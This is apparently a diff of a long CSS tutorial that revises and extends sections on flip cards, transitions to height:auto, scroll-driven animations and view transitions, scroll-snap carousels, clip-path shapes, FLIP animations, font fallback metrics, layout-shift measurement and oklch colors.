-Scenario: Build a 3D study flashcard with a Front question and Back answer that flips `180deg` along the Y-axis when toggled (and falls back to an opacity swap under `prefers-reduced-motion: reduce`). Avoid the spec trap where `overflow: hidden` on the `preserve-3d` wrapper flattens 3D space!
+Scenario: Build a 3D study flashcard with a Front question and Back answer that flips `180deg` along the Y-axis when toggled (and swaps the two sides without any motion under `prefers-reduced-motion: reduce`). Avoid the spec trap where `overflow: hidden` on the `preserve-3d` wrapper flattens 3D space!
 ```
 
 #### 1. Baseline: `overflow: hidden` Placed Directly on `preserve-3d` Wrapper **Cancels 3D & Shows Reversed Text!**
@@ -7068,7 +7977,7 @@ Animating `width` triggers Layout + Paint on every frame instead of running on t
 
 #### 2. Optimal: `transform: scaleX(0)` With Dynamic `transform-origin` Flip **100% Compositor-Driven Directional Sweep**
 
-Rest at `scaleX(0)` with `transform-origin: right`; on `:hover` / `:focus-visible`, flip `transform-origin: left` and animate to `scaleX(1)` so entry grows from the left and exit retracts cleanly into the right!
+Rest at `scaleX(0)` with `transform-origin: right`; on `:hover` / `:focus-visible`, flip `transform-origin: left` and animate to `scaleX(1)` so entry grows from the left and exit retracts cleanly into the right! Note that `transform-origin` has no logical keywords: `inline-start` and `inline-end` are invalid there, and the browser would silently keep the center. For right-to-left pages, swap the two values with `:dir(rtl)`.
 
 ```html
 <a class="nav-link-sweep" href="/architecture">Architecture</a>
@@ -7088,14 +7997,14 @@ Rest at `scaleX(0)` with `transform-origin: right`; on `:hover` / `:focus-visibl
     block-size: 2px;
     background: currentColor;
     transform: scaleX(0);
-    transform-origin: inline-end; /* Retracts toward trailing edge on mouse leave */
+    transform-origin: right; /* Retracts toward the right edge on mouse leave */
     transition: transform 220ms cubic-bezier(0.22, 1, 0.36, 1);
 }
 
 .nav-link-sweep:hover::after,
 .nav-link-sweep:focus-visible::after {
     transform: scaleX(1);
-    transform-origin: inline-start; /* Enters from leading edge on hover/focus */
+    transform-origin: left; /* Enters from the left edge on hover/focus */
 }
 ```
 
@@ -7117,16 +8026,18 @@ Historically, CSS had an infamous blind spot: you **could not transition an elem
 1. **`@keyframes` Lifecycle & `animation-fill-mode`:**
    - `none` (default): before `animation-delay` expires and after `100%` finishes, the element snaps back to its base stylesheet values.
    - `backwards`: applies the `0%` (`from`) keyframe **immediately during `animation-delay`** (crucial for staggered card entrances `animation-delay: calc(var(--i) * 60ms)` so cards don't sit visible at `opacity: 1` waiting for their delay to start!).
-   - `forwards`: retains the `100%` (`to`) keyframe after completion (warning: remember Topic 25 — retaining `transform: translateY(0)` via `forwards` keeps a Stacking Context alive!).
+   - `forwards`: retains the `100%` (`to`) keyframe after completion (warning: remember Topic 25 — a `forwards` animation of `transform` or `opacity` keeps a Stacking Context alive, even when the last keyframe is `transform: none`!).
    - `both`: combines `backwards` + `forwards`.
 2. **Timing Functions (`cubic-bezier()`, `linear()`, `steps()`):**
-   - **`cubic-bezier(x1, y1, x2, y2)`:** Single-arch curves (`x1, x2` clamped to `[0..1]`; `y` can overshoot `> 1` for one single bounce).
+   - **`cubic-bezier(x1, y1, x2, y2)`:** Single-arch curves (`x1` and `x2` must be between `0` and `1`, or the whole value is invalid; `y` can go above `1` for one single overshoot).
    - **`linear(0, 0.45 20%, 1.06 65%, 0.99 85%, 1)`:** Piecewise multi-point easing function capable of modeling real damped **multi-oscillation physics springs** and elastic bounces directly in CSS!
    - **`steps(N, end)`:** Discrete staircase jumps (zero smooth interpolation between frames) — powers frame-by-frame pixel/SVG sprite strips and terminal blinking cursors!
 3. **Animating `display: none` & Top-Layer Overlays (`@starting-style` + `allow-discrete`):**
    - **Why entry transitions failed before:** When an element flips from `display: none` to `display: block`, it had no previous Render Tree box, so the browser jumped straight to its open styles with nothing to transition *from*!
    - **`@starting-style { opacity: 0; scale: 0.96; }`** declares the synthetic **"before-first-frame" styles** used the instant an element first enters the Render Tree!
    - **`transition-behavior: allow-discrete`** (or `allow-discrete` keyword inside `transition: opacity 200ms, display 200ms allow-discrete, overlay 200ms allow-discrete`) tells the browser: when closing back to `display: none` (and leaving the Top Layer `overlay`), **wait until the `200ms` fade finishes before flipping `display` to `none`**!
+
+> **Diagram:** `discrete-timeline` — Closing a Dialog: display and overlay Must Wait for the Fade. opacity fades for 200ms while `display` and `overlay` stay active, and both switch at the end.
 
 ```text
 Example 1: Lifecycle of a Pure-CSS `<dialog>` / `[popover]` Entry & Exit Transition
@@ -7169,7 +8080,52 @@ console.log([0, 0.24, 0.25, 0.5, 0.99, 1].map((t) => evalStepsEnd(t, 4)));
 
 > **Warning**
 >
-> When animating Top-Layer `<dialog>` or `[popover]` exits, you must transition **both** `display 200ms allow-discrete` **and** `overlay 200ms allow-discrete`! Omitting `overlay` drops the dialog out of the Top Layer at `t = 0ms` (causing its `::backdrop` to vanish abruptly and clipping the fading dialog behind page elements during its `200ms` exit!).
+> When animating Top-Layer `<dialog>` or `[popover]` exits, transition **both** `display 200ms allow-discrete` **and** `overlay 200ms allow-discrete`! Without `overlay`, the dialog drops out of the Top Layer at `t = 0ms` (its `::backdrop` vanishes abruptly and the fading dialog can slip behind other page elements during its `200ms` exit). At the end of 2026 only Chromium browsers support the `overlay` property; Safari and Firefox ignore that one line and may show a less smooth exit. Treat the exit animation as decoration.
+
+#### Animating to `height: auto`
+
+1. `auto` is a keyword, so a transition from `height: 0` to `height: auto` jumps. Three ways solve it:
+2. **Grid rows (works everywhere):** Put the content in a grid with one row and animate `grid-template-rows` from `0fr` to `1fr`. The inner element needs `overflow: hidden` and `min-height: 0`.
+3. **`interpolate-size: allow-keywords` on `:root` (Chromium only):** After this one line, transitions to `auto`, `min-content` and `fit-content` just work. Other browsers ignore it and the panel opens without motion, which is a good fallback.
+4. **`::details-content`:** Animates a native `<details>` without extra elements.
+5. All three run layout on every frame. That is acceptable for one panel. Do not do it for a long list.
+
+```css
+/* Works in every current browser */
+.panel {
+    display: grid;
+    grid-template-rows: 0fr;
+    transition: grid-template-rows 250ms ease;
+}
+.panel.is-open {
+    grid-template-rows: 1fr;
+}
+.panel > div {
+    min-block-size: 0;
+    overflow: hidden;
+}
+
+/* Native <details>: animated in Chromium, instant elsewhere */
+:root {
+    interpolate-size: allow-keywords;
+}
+details::details-content {
+    block-size: 0;
+    overflow: clip;
+    transition:
+        block-size 250ms ease,
+        content-visibility 250ms allow-discrete;
+}
+details[open]::details-content {
+    block-size: auto;
+}
+```
+
+#### `sibling-index()`: Stagger Without Inline Styles
+
+1. `sibling-index()` is the position of the element among its siblings, starting at 1. `sibling-count()` is the number of siblings.
+2. It replaces the `style="--i: 3"` attributes in staggered animations: `animation-delay: calc((sibling-index() - 1) * 80ms)`.
+3. All browsers since August 2026. For older ones keep `--i`, or accept that all items appear together.
 
 ### Questions
 
@@ -7371,6 +8327,56 @@ Paint the gradient once onto `::after` and translate it purely on the GPU compos
 }
 ```
 
+4. A FAQ Panel Opens Smoothly but Closes With a Jump
+
+```text
+Scenario: An accordion animates max-height from 0 to 1000px in 400ms because "height: auto cannot be animated".
+Users say: "Opening is fast, but after the click on close nothing happens for a moment, then it snaps shut."
+The answer text is 100px high. Explain with numbers and replace the technique.
+```
+
+#### 1. Baseline: `max-height: 1000px` Guess **90% of the Animation Is Invisible**
+
+The browser animates the limit, not the real height. The content is only 100px high, so only the part of the animation between 0 and 100px is visible. When closing, the limit moves from 1000px to 100px first, and nothing changes on the screen.
+
+```javascript
+// Linear timing: at which time does max-height reach the real content height?
+function visiblePart(maxPx, contentPx, durationMs) {
+    const visibleMs = (contentPx / maxPx) * durationMs;
+    return { openingVisibleMs: visibleMs, closingDelayMs: durationMs - visibleMs };
+}
+
+console.log(visiblePart(1000, 100, 400)); // { openingVisibleMs: 40, closingDelayMs: 360 }
+```
+
+#### 2. Optimal: `grid-template-rows: 0fr` to `1fr` **Real Height, No Guess**
+
+An `fr` row in a grid without a fixed height resolves to the content height, and `0fr` is zero. The browser can interpolate between the two numbers. Measured with a 100px panel: 50px at half time, 100px at the end. Also hide the closed content from the keyboard with `visibility` or, better, use a native `<details>` element.
+
+```css
+.faq-panel {
+    display: grid;
+    grid-template-rows: 0fr;
+    visibility: hidden; /* links inside a closed panel must not get focus */
+    transition:
+        grid-template-rows 250ms ease,
+        visibility 250ms;
+}
+.faq-panel.is-open {
+    grid-template-rows: 1fr;
+    visibility: visible;
+}
+.faq-panel > div {
+    min-block-size: 0;
+    overflow: hidden;
+}
+@media (prefers-reduced-motion: reduce) {
+    .faq-panel { transition: none; }
+}
+```
+
+> **Interactive animation:** `q31-accordion-close`
+
 ---
 
 <a id="32-scroll-driven-animations-and-view-transitions"></a>
@@ -7393,14 +8399,17 @@ Two modern web platform APIs replace hundreds of lines of main-thread JavaScript
      - `animation-range: entry 0% entry 100%` runs strictly while the card is entering the bottom of the screen.
      - `animation-range: exit 0% exit 100%` runs while exiting the top.
      - `animation-range: cover 0% cover 100%` spans from first pixel entering bottom to last pixel leaving top.
-   - Note: Set `animation-duration: 1ms` (or `auto`) under `@supports (animation-timeline: scroll())` so Firefox/older fallback browsers without scroll timelines don't get stuck mid-keyframe!
+   - Only animations of `transform`, `opacity` and a few other compositor properties run off the main thread; a scroll-driven `width` or `color` animation still costs layout or paint.
+   - Support: Chrome 115, Safari 26 and Firefox 159 (Baseline newly available since October 2026). Put the whole animation inside `@supports (animation-timeline: scroll())`; without it, an older browser would play the same keyframes once on page load.
 2. **The View Transitions API (Same-Document SPA & Cross-Document MPA):**
    - **How it works under the hood:**
      1. Captures rasterized "Old" screenshots of the page and any named elements (`view-transition-name: hero-card`).
      2. Applies the DOM update (either inside `document.startViewTransition(() => updateDOM())` in an SPA, or across a real `<a href>` navigation when both pages declare **`@view-transition { navigation: auto; }`**!).
      3. Captures live "New" states and builds a temporary Top-Layer pseudo-element tree (`::view-transition-group(name)` → `::view-transition-image-pair(name)` → `::view-transition-old(name)` + `::view-transition-new(name)`).
      4. Smoothly morphs geometry (`width`, `height`, `transform`) on the group while cross-fading `old` and `new` snapshots!
-   - **Critical Invariant:** Every visible element on screen at the same moment **must have a UNIQUE `view-transition-name`**! If two visible cards share `view-transition-name: post-thumb` simultaneously, the entire View Transition **aborts immediately**!
+   - **Critical Invariant:** Every visible element on screen at the same moment **must have a UNIQUE `view-transition-name`**! If two visible cards share `view-transition-name: post-thumb` simultaneously, the browser **skips the whole animation**. The DOM update or the navigation still happens, only without motion.
+
+> **Diagram:** `view-timeline` — animation-timeline: view() Follows the Card Through the Window. card below the edge = `entry 0%`, fully inside = `entry 100%`, touching the top = `exit 0%`, gone = `exit 100%`.
 
 ```text
 Example 1: View Transition Pseudo-Element Tree Generated During Morph
@@ -7436,11 +8445,41 @@ console.log(viewCoverProgress(-200, 200, 800)); // 1    (bottom edge just cleare
 ```
 
 - **Strength — Zero-JavaScript reading progress bars & scroll-linked parallax.** `animation-timeline: scroll(root)` runs smoothly at 120 fps even when the main JS thread is completely blocked!
-- **Weakness — Duplicate `view-transition-name` aborts the entire transition.** Assign unique names per item (`style="view-transition-name: project-card-42"` or CSS `view-transition-name: match-element`)!
+- **Weakness — Duplicate `view-transition-name` aborts the entire transition.** Assign unique names per item (`style="view-transition-name: project-card-42"`). For changes inside one page, CSS `view-transition-name: match-element` creates a unique name for each element. It cannot connect two different documents, so cross-page transitions still need explicit names.
 
 > **Tip**
 >
 > Modern View Transitions Level 2 introduces **`view-transition-class: card`** alongside unique `view-transition-name: card-42`! That way each of your 20 list items keeps its mandatory unique name (`card-1`..`card-20`), while **one single CSS rule** `::view-transition-group(*.card) { animation-duration: 260ms; }` styles all 20 morph animations without generating 20 CSS rules!
+
+#### Scroll Snap: Clean Stops Without a Carousel Library
+
+1. **`scroll-snap-type: x mandatory`** on the scroll container: after scrolling, the browser always rests on a snap point. **`proximity`** snaps only when the user is already close to one.
+2. **`scroll-snap-align: start`** (or `center`) on each item defines the snap point.
+3. **`scroll-padding`** on the container moves the snap line, for example below a sticky header.
+4. **`scroll-snap-stop: always`** prevents that one fast swipe jumps over several items.
+5. Do not use `mandatory` for vertical pages or items taller than the screen: the user may never be able to rest on the part in the middle.
+6. The scroll container must be reachable with the keyboard. Chrome and Firefox make a scroll container focusable when it has no focusable child, but `tabindex="0"` with a label is still the safe choice.
+7. Chromium can also create the controls: `::scroll-button(inline-end)` makes real "next" buttons and `::scroll-marker` makes the dots, both with keyboard support. Other browsers show the plain scroller, which is a complete fallback.
+
+#### Scroll-Triggered Animations and Scoped View Transitions
+
+1. A scroll-**driven** animation follows the scroll position. A scroll-**triggered** animation starts at a scroll position and then plays with normal time. The new `animation-trigger` property does the second in Chromium (Chrome 146). Elsewhere use `IntersectionObserver` and add a class.
+2. `element.startViewTransition()` limits a view transition to one part of the page, so the rest stays interactive. Chromium only (Chrome 147).
+3. Cross-document view transitions work in all browsers since December 2026 (Firefox 162). Both pages must have the same origin.
+
+```javascript
+// Same-document transition with a fallback for old browsers and for reduced motion
+async function updateWithTransition(update) {
+    const calm = matchMedia("(prefers-reduced-motion: reduce)").matches;
+    if (!document.startViewTransition || calm) {
+        await update();
+        return;
+    }
+    const transition = document.startViewTransition(update);
+    await transition.finished;
+}
+// updateWithTransition(() => list.append(card));
+```
 
 ### Questions
 
@@ -7495,7 +8534,7 @@ Fix width at `100%` once and drive `transform: scaleX()` directly from the root 
         z-index: 100;
         block-size: 3px;
         background: linear-gradient(90deg, #2dd4bf, #c084fc);
-        transform-origin: inline-start;
+        transform-origin: left; /* logical keywords are not valid here */
         animation: growProgress auto linear both;
         animation-timeline: scroll(root block);
     }
@@ -7508,7 +8547,7 @@ Fix width at `100%` once and drive `transform: scaleX()` directly from the root 
 
 ```text
 Scenario: A developer writes `.album-thumb { view-transition-name: album-art; }` on a grid of 12 visible album cards so clicking any card morphs into `/albums/42`'s `.album-hero { view-transition-name: album-art; }`.
-Bug: Clicking any card does NOTHING (transition aborts silently with `InvalidStateError: Duplicate view-transition-name: album-art`)! Fix both the MPA `@view-transition` rule and unique/active naming.
+Bug: Clicking a card opens the page, but nothing animates. The console says `Unexpected duplicate view-transition-name: album-art` (with `startViewTransition()`, the `ready` promise rejects with an `InvalidStateError`). Fix both the MPA `@view-transition` rule and unique/active naming.
 ```
 
 #### 1. Baseline: Static Class Applying Identical `view-transition-name` to 12 Visible Cards **Transition Aborts!**
@@ -7562,7 +8601,7 @@ Give each album its unique deterministic ID (`album-art-1`, `album-art-2`) match
 3. Scroll-Triggered Card Reveal Using `animation-timeline: view()` + `entry` Range (Zero `IntersectionObserver`)
 
 ```text
-Scenario: Fade and lift feature cards cleanly into view as they enter the bottom `25%` of the viewport (`entry 10% entry 90%`) without shipping a JavaScript `IntersectionObserver`, while guaranteeing cards remain 100% visible on browsers without `view()` or when reduced motion is enabled.
+Scenario: Fade and lift each feature card while it enters the viewport from the bottom (from 10% to 85% of its `entry` phase) without shipping a JavaScript `IntersectionObserver`, while guaranteeing cards remain 100% visible on browsers without `view()` or when reduced motion is enabled.
 ```
 
 #### 1. Baseline: Defaulting `.card { opacity: 0 }` Waiting for JS `IntersectionObserver` **Blank Page When JS Fails!**
@@ -7611,6 +8650,66 @@ Gate the scroll-reveal animation strictly behind **both** `prefers-reduced-motio
 }
 ```
 
+4. Build a Product Carousel With HTML and CSS Only
+
+```text
+Scenario: A shop page loads a 40 KB carousel library for a row of six products.
+Requirements: swipe on touch, arrow keys on desktop, always rest on a full card, usable for screen readers, works without JavaScript, no layout shift.
+```
+
+#### 1. Baseline: Library With Cloned Slides **Extra Script, Duplicate Content**
+
+Many libraries clone slides to create an endless loop. A screen reader then reads some products twice, and the row is empty until the script has run.
+
+```html
+<div class="carousel" data-loop="true">
+    <div class="track"><!-- slides and their clones are created by a script --></div>
+</div>
+```
+
+#### 2. Optimal: A List in a Snapping Scroll Container **0 KB, Complete Fallback**
+
+The row is a normal list. The fourth card is cut off on purpose, which shows users that there is more. In Chromium the two pseudo-elements add buttons; the text after `/` is their accessible name.
+
+```html
+<section aria-labelledby="popular-title">
+    <h2 id="popular-title">Popular this week</h2>
+    <ul class="carousel" role="list" tabindex="0" aria-labelledby="popular-title">
+        <li><a href="/p/1">Desk lamp</a></li>
+        <li><a href="/p/2">Notebook</a></li>
+        <li><a href="/p/3">Backpack</a></li>
+        <li><a href="/p/4">Water bottle</a></li>
+    </ul>
+</section>
+```
+
+```css
+.carousel {
+    display: grid;
+    grid-auto-flow: column;
+    grid-auto-columns: min(80%, 16rem);
+    gap: 1rem;
+    margin: 0;
+    padding: 0;
+    list-style: none;
+    overflow-x: auto;
+    overscroll-behavior-x: contain; /* a swipe at the end does not trigger "go back" */
+    scroll-snap-type: x mandatory;
+}
+.carousel > li {
+    scroll-snap-align: start;
+}
+
+@supports selector(::scroll-button(inline-end)) {
+    .carousel::scroll-button(inline-start) { content: "←" / "Previous products"; }
+    .carousel::scroll-button(inline-end)   { content: "→" / "Next products"; }
+}
+
+@media (prefers-reduced-motion: no-preference) {
+    .carousel { scroll-behavior: smooth; }
+}
+```
+
 ---
 
 <a id="33-filters-blend-modes-clipping-and-masking"></a>
@@ -7627,7 +8726,7 @@ Gate the scroll-reveal animation strictly behind **both** `prefers-reduced-motio
 CSS brings GPU fragment-shader effects — Gaussian blurs, alpha-contour shadows, blend modes, vector clipping polygons, alpha/luminance masks, and aspect-locked media cropping — straight to any DOM subtree.
 
 1. **`filter` vs `backdrop-filter` vs `box-shadow`:**
-   - **`box-shadow`** always traces the element's **rectangular border-box**, even if the element is a transparent PNG logo or clipped triangle!
+   - **`box-shadow`** always traces the element's **border box** (including its `border-radius`), even if the element is a transparent PNG logo or clipped triangle!
    - **`filter: drop-shadow(0 8px 16px rgb(0 0 0 / 0.45))`** runs on the element's **composited alpha silhouette**, casting a crisp shadow directly around transparent SVG paths, PNG cutouts, or speech-bubble arrows!
    - **`backdrop-filter: blur(12px) saturate(140%)`** samples and blurs **whatever pixels already painted behind** a semi-transparent element (requiring a translucent `background: rgb(17 21 26 / 0.72)`!). Keep blur radii reasonable (`8px–16px`) and avoid stacking 15 overlapping `backdrop-filter` cards on low-end mobile GPUs, because each one requires a GPU framebuffer read-back pass every scroll frame!
 2. **`clip-path` vs `mask-image`:**
@@ -7683,6 +8782,29 @@ console.log(JSON.stringify(computeObjectFitCover(1600, 900, 300, 300)));
 > **Warning**
 >
 > Putting `clip-path: polygon(...)` and `box-shadow` (or `filter: drop-shadow(...)`) on the **exact same element** clips away the shadow outside the polygon! Always apply `filter: drop-shadow(...)` on the **parent wrapper** and `clip-path` on the **child element**.
+
+#### `shape()` and `corner-shape`
+
+1. **`clip-path: shape(...)`** draws a curve with normal CSS units. Unlike `path()`, which accepts only pixels, it can use `%`, `rem` and `calc()`, so the shape scales with the box. All browsers since February 2026.
+2. Two `shape()` values animate smoothly when they have the same commands in the same order, like polygons with the same number of points.
+3. **`corner-shape: squircle | bevel | scoop | notch`** changes the form of the corner that `border-radius` defines. Border, `box-shadow` and `outline` follow it, so the wrapper trick from Question 1 is not needed. Chrome 139 and Safari 27.3; Firefox shows the normal round corner.
+
+```css
+.wave-bottom {
+    clip-path: shape(
+        from 0% 0%,
+        line to 100% 0%,
+        line to 100% 85%,
+        curve to 0% 85% with 75% 100% / 25% 70%,
+        close
+    );
+}
+
+.badge {
+    border-radius: 16px;
+    corner-shape: bevel; /* unsupported: the badge simply has round corners */
+}
+```
 
 ### Questions
 
@@ -7784,12 +8906,12 @@ A painted `#0b0d10` overlay only fakes transparency when the surface behind it i
 3. Fix Broken `clip-path: polygon()` Transition That Snaps Instantly Instead of Morphing
 
 ```text
-Scenario: Transitioning `.panel` from a 3-vertex triangle `polygon(50% 0%, 100% 100%, 0% 100%)` to a 4-vertex full rectangle `polygon(0% 0%, 100% 0%, 100% 100%, 0% 100%)` snaps abruptly at `50%` duration instead of morphing smoothly! Fix the vertex topology.
+Scenario: Transitioning `.panel` from a 3-vertex triangle `polygon(50% 0%, 100% 100%, 0% 100%)` to a 4-vertex full rectangle `polygon(0% 0%, 100% 0%, 100% 100%, 0% 100%)` jumps to the new shape at once instead of morphing smoothly! Fix the vertex topology.
 ```
 
-#### 1. Baseline: Mismatched `3`-Vertex vs `4`-Vertex Polygons **Discrete Snap Fallback**
+#### 1. Baseline: Mismatched `3`-Vertex vs `4`-Vertex Polygons **No Transition Starts**
 
-CSS cannot interpolate between a 3-point polygon and a 4-point polygon!
+CSS cannot interpolate between a 3-point polygon and a 4-point polygon! In a transition the new value applies immediately and no `transitionrun` event fires. In `@keyframes` the same pair switches at `50%` of the segment.
 
 ```html
 <div class="morph-panel-snap"></div>
@@ -7846,7 +8968,7 @@ When an interface stutters below 60 fps, the root cause is almost always one of 
    - Browsers normally batch all DOM/CSS style writes and run **one single Layout pass** at the end of the frame right before Paint.
    - However, if JavaScript **writes a style** (`card.style.width = ...`) and immediately **reads a geometric layout getter** (`el.offsetWidth`, `el.offsetHeight`, `el.clientTop`, `el.scrollTop`, `el.getBoundingClientRect()`, `getComputedStyle(el).width`) on the next line, the browser *must flush pending style + layout synchronously right inside your JS function* so it doesn't return stale numbers!
    - Doing `read → write → read → write` inside a `for` loop over `N` elements triggers **`N` synchronous reflows** back-to-back (**Layout Thrashing**)! Fix: **batch all reads into an array first, then perform all writes second**!
-2. **The FLIP Technique (**F**irst, **L**ast, **I**nvert, **P**lay) for 60fps Layout Transitions:**
+2. **The FLIP Technique (First, Last, Invert, Play) for 60fps Layout Transitions:**
    - How do you animate a card reordering across a CSS Grid or expanding into a detail banner when Grid track positions cannot be smoothly transitioned directly?
    - **F (First):** Read `first = el.getBoundingClientRect()` *before* mutating the DOM/class.
    - **L (Last):** Mutate the DOM/class to its final layout immediately and read `last = el.getBoundingClientRect()`.
@@ -7856,6 +8978,8 @@ When an interface stutters below 60 fps, the root cause is almost always one of 
    - Every promoted GPU texture layer consumes `width × DPR × height × DPR × 4 bytes` of uncompressed RGBA GPU memory (`400×300` CSS px at `2×` Retina = `1.83 MB` per card; `200` cards = **`366 MB` VRAM** — crashing mobile Safari tabs!).
    - Furthermore, **Implicit Promotion Overlap**: if one low `z-index: 1` element gets promoted to a GPU layer, *every normal element overlapping above it at `z-index: 2..50`* may also be forced onto separate GPU layers just to preserve stacking paint order!
    - **`will-change` Rule:** Never scatter `will-change: transform` across hundreds of resting cards; apply it sparingly on genuinely active interactive surfaces (or let active CSS animations/transitions promote and demote layers automatically).
+
+> **Diagram:** `layout-thrashing` — Mixing Reads and Writes Forces One Layout per Item. read, write, forced layout, read, write, forced layout ... compared with all reads, all writes, one layout.
 
 ```text
 Example 1: Layout Thrashing Loop (`N` Reflows) vs Batched Read/Write (`1` Reflow)
@@ -7907,6 +9031,30 @@ console.log(estimateLayerVramMB(400, 300, 2, 200));
 > **Warning**
 >
 > Never ship `* { will-change: transform, opacity; }` in production! Besides exhausting mobile GPU VRAM and causing white-screen tab crashes on iOS, permanent `will-change: transform` turns **every element on the page into a Stacking Context and `position: fixed` trap** simultaneously!
+
+#### A Reusable `flip()` Helper
+
+1. The helper measures, changes the DOM, measures again and plays the difference. Nothing else in the page must know about it.
+2. It animates the individual `translate` property, so an existing `transform` on the element is not lost.
+3. It checks `prefers-reduced-motion` and skips the motion when both positions are equal.
+4. When you move an element to a new parent, `append()` removes and inserts it. An `<iframe>` inside reloads, and focus and running CSS animations are lost. `parent.moveBefore(node, null)` moves the node and keeps this state (Chrome 133 and Firefox 144, not in Safari yet).
+
+```javascript
+function flip(el, mutate, { duration = 280 } = {}) {
+    const first = el.getBoundingClientRect(); // First
+    mutate(); //                                 Last: change the DOM now
+    const last = el.getBoundingClientRect();
+    const dx = first.left - last.left; //        Invert
+    const dy = first.top - last.top;
+    const calm = matchMedia("(prefers-reduced-motion: reduce)").matches;
+    if (calm || (dx === 0 && dy === 0)) return null;
+    return el.animate( //                        Play
+        [{ translate: `${dx}px ${dy}px` }, { translate: "0 0" }],
+        { duration, easing: "cubic-bezier(0.22, 1, 0.36, 1)" }
+    );
+}
+// flip(card, () => doneList.append(card));
+```
 
 ### Questions
 
@@ -8302,7 +9450,7 @@ body {
 
 #### 2. Optimal: Metric-Calibrated Local Fallback `@font-face` Using `size-adjust` & `ascent-override` **Zero Line-Wrap Reflow on Swap**
 
-Define a synthetic `@font-face` wrapping `local("Arial")` with calibrated `size-adjust`, `ascent-override`, and `descent-override` so line breaks and box heights match the web font within `< 1px`!
+Define a synthetic `@font-face` wrapping `local("Arial")` with calibrated `size-adjust`, `ascent-override`, and `descent-override` so line breaks and box heights are very close to the web font. The numbers below are examples: calculate them for your own font pair (tools such as Fontaine or Capsize do it, and some frameworks do it automatically). `size-adjust` works in all current browsers; Safari supports `ascent-override` and `descent-override` only since version 27.3.
 
 ```css
 @font-face {
@@ -8324,7 +9472,52 @@ Define a synthetic `@font-face` wrapping `local("Arial")` with calibrated `size-
 body {
     font-family: "Plus Jakarta Sans", "Jakarta Fallback", sans-serif;
 }
-/* Fallback renders instantaneously at t=0ms with calibrated line breaks -> ~0.000 CLS when WOFF2 swaps in! */
+/* The fallback text wraps almost like the web font -> CLS close to 0 when the WOFF2 swaps in */
+```
+
+4. Lighthouse Shows CLS 0, but Real Users Have CLS 0.21
+
+```text
+Scenario: The lab test of a news page is perfect. The field data (75th percentile, phones) shows CLS = 0.21.
+Known facts: the shift happens after the page is loaded, mostly on long articles.
+Which HTML and CSS causes does a lab test miss, and how do you find them?
+```
+
+#### 1. Baseline: Trusting the Load Test **Only the First Seconds Are Measured**
+
+A lab test loads the page once, without scrolling or clicking. Field CLS counts unexpected shifts during the **whole visit**. Shifts within 500 ms after a click or key press are not counted, but shifts during scrolling are.
+
+```html
+<!-- Three shifts that appear only after scrolling -->
+<img src="/chart.avif" loading="lazy" alt="Traffic chart" />           <!-- no width and height -->
+<div class="ad-slot"></div>                                           <!-- grows when the ad arrives -->
+<section class="comments" style="content-visibility: auto"></section> <!-- no contain-intrinsic-size -->
+```
+
+#### 2. Optimal: Measure in the Field, Then Reserve Space **Fix the Cause, Not the Score**
+
+Log each shift with its element. The largest entries usually name the problem directly. Then reserve the space: image dimensions, a minimum height for ad slots, and an intrinsic size for skipped sections.
+
+```javascript
+// Browser code: list the elements that moved
+function logLayoutShifts() {
+    new PerformanceObserver((list) => {
+        for (const entry of list.getEntries()) {
+            if (entry.hadRecentInput) continue; // caused by the user: not part of CLS
+            console.log(entry.value.toFixed(3), entry.sources?.map((s) => s.node));
+        }
+    }).observe({ type: "layout-shift", buffered: true });
+}
+```
+
+```css
+.ad-slot {
+    min-block-size: 250px; /* the most common ad height in this slot */
+}
+.comments {
+    content-visibility: auto;
+    contain-intrinsic-size: auto 1200px;
+}
 ```
 
 ---
@@ -8348,7 +9541,7 @@ How perceptual color spaces (`oklch`), variable fonts, Houdini typed `@property`
 - **Dynamic Tint/Shade Mixing** `color-mix(in oklch, ...)` <!-- great -->
 - **1-Line Dual-Theme Value** `light-dark(#0f172a, #f8fafc)` <!-- great -->
 
-For twenty-five years, CSS forced designers into cylindrical sRGB **`hsl()`** — a mathematical coordinate hack from 1970s television hardware whose "Lightness" (`L`) completely ignores human retinal cone sensitivity (`hsl(60 100% 50%)` yellow has **`0.928` luminance** while `hsl(240 100% 50%)` blue has **`0.072` luminance** — making automated accessible hover/badge palettes in HSL impossible!). CSS Color Level 4 & 5 solve this permanently.
+For twenty-five years, CSS forced designers into cylindrical sRGB **`hsl()`** — a simple remapping of RGB from 1970s computer graphics whose "Lightness" (`L`) completely ignores human retinal cone sensitivity (`hsl(60 100% 50%)` yellow has **`0.928` luminance** while `hsl(240 100% 50%)` blue has **`0.072` luminance** — making automated accessible hover/badge palettes in HSL impossible!). CSS Color Level 4 & 5 solve this permanently.
 
 1. **`oklch(L C H / alpha)` — Why It Replaces `hsl()` for Design Systems:**
    - **`L` (Perceptual Lightness `0..1` or `0%..100%`):** Derived from Björn Ottosson's 2020 **Oklab** human-vision model. Rotate hue `H` across all `360°` while keeping `L = 0.72` fixed, and **every single status badge (green, amber, blue, violet, rose) maintains near-identical WCAG contrast against `#0f172a`**!
@@ -8368,13 +9561,13 @@ Example 1: HSL `L = 50%` Contrast Failure vs OKLCH `L = 75%` Uniform Accessibili
 
 White text / dark #0f172a card with 3 status pills generated by rotating Hue ONLY:
 
-A. HSL (`hsl(H 90% 50%)`):
-   - Yellow (H=60):  luminance = 0.928 --> blinding neon on dark, unreadable white-on-yellow!
-   - Blue   (H=240): luminance = 0.072 --> dark navy, unreadable dark-on-dark (1.8:1 FAIL)!
+A. HSL (`hsl(H 100% 50%)`):
+   - Yellow (H=60):  luminance = 0.928 --> very bright on dark, unreadable with white text (1.07:1)
+   - Blue   (H=240): luminance = 0.072 --> unreadable on the dark card (2.08:1 FAIL)
 
 B. OKLCH (`oklch(0.76 0.14 H)`):
    - Yellow/Amber (H=85), Emerald (H=155), Blue (H=250), Violet (H=305)
-   --> ALL FOUR share ~identical perceptual lightness & pass WCAG AA >= 6.5:1 on #0f172a!
+   --> measured contrast on #0f172a: 8.81, 8.25, 8.25, 7.92 (all pass WCAG AA and AAA)
 ```
 
 > **Analogy** 🎛️
@@ -8409,13 +9602,28 @@ console.log(lumYellow, lumBlue, Number((lumYellow / lumBlue).toFixed(1)));
 >
 > Pair `:root { color-scheme: light dark; }` with `[data-theme="light"] { color-scheme: light; }` and `[data-theme="dark"] { color-scheme: dark; }`: now one token set using **`light-dark(#f8fafc, #0b0d10)`** honors **both** automatic OS preference **and** manual user theme-picker overrides with zero duplicated `@media` + `[data-theme]` token blocks!
 
+#### `contrast-color()` and Its Limits
+
+1. `contrast-color(var(--brand))` returns black or white, whichever has more contrast with the given color. All browsers since April 2026.
+2. It solves the problem of a brand color that the customer chooses: the text on the button stays readable.
